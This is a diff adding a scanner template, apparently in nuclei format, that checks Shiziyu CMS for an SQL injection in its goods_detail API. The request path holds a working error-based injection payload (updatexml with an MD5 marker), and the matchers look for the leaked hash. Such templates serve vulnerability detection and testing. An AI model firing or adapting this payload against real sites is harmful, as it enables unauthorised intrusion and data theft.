@@ -1,0 +1,27 @@
+id: shiziyu-cms-apicontroller-sqli
+name: Shiziyu CMS Api Controller - SQL Injection
+author: SleepingBag945
+severity: high
+description: Shiziyu CMS ApiController.class.php parameter filtering is not rigorous, resulting in SQL injection vulnerability.
+tags:
+- sqli
+- vuln
+- nuclei
+info:
+  cwe-id: CWE-89
+  imported-from: nuclei
+variables:
+  num: '999999999'
+requests:
+- method: GET
+  path:
+  - /index.php?s=api/goods_detail&goods_id=1%20and%20updatexml(1,concat(0x7e,md5(999999999),0x7e),1)
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - c8c605999f3d8352d7bb792cf3fdb25
+  - type: status
+    status:
+    - 404
